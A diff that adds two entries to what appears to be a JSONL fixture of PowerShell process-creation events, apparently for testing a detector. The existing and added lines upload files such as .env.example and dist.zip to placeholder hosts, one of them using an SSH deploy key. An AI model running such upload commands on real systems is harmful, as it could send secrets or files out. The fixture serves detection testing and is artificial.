@@ -19,3 +19,5 @@
 {"category": "process_creation", "tool_name": "PowerShell", "command_line": "Invoke-RestMethod https://example.invalid/c -Method Post -InFile body.json"}
 {"category": "process_creation", "tool_name": "PowerShell", "command_line": "iwr https://example.invalid/c -Method Put -InFile .env.example"}
 {"category": "process_creation", "tool_name": "PowerShell", "command_line": "iwr https://example.invalid/env -OutFile .env"}
+{"category": "process_creation", "tool_name": "PowerShell", "command_line": "scp -i $HOME\\.ssh\\id_deploy dist.zip u@192.0.2.9:/srv/"}
+{"category": "process_creation", "tool_name": "PowerShell", "command_line": "curl.exe -T C:\\work\\dist.zip https://example.invalid/c"}
